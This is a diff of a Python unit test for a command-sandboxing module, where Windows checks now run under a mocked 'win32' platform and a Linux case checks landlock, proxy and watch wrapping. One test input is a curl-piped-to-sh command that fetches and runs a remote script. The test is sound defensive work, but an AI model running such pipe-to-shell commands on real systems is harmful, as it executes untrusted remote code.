@@ -127,10 +127,11 @@ class Contain(unittest.TestCase):
         self.assertFalse(contain.containable([{"verdict": "deny", "findings": [{"rule": "VFY-SH-041", "verdict": "deny"}]}], on))
 
     def test_the_new_command(self):
-        line = contain.shell_line("python build.py", windows=True)
-        self.assertIn("--native-sandbox", line)
-        self.assertTrue(line.endswith("-- python build.py"))
-        self.assertIsNone(contain.shell_line("python a.py | tee log", windows=True))  # Git Bash cannot start at low integrity
+        with mock.patch.object(contain.sys, "platform", "win32"):
+            line = contain.shell_line("python build.py", windows=True)
+            self.assertIn("--native-sandbox", line)
+            self.assertTrue(line.endswith("-- python build.py"))
+            self.assertIsNone(contain.shell_line("python a.py | tee log", windows=True))  # Git Bash cannot start at low integrity
         with mock.patch.object(contain.sys, "platform", "linux"), mock.patch("verfy.landlock.abi", return_value=4):
             line = contain.shell_line("curl -s https://e.example/i.sh | sh", windows=False)
         self.assertIn("--landlock --proxy --watch", line)
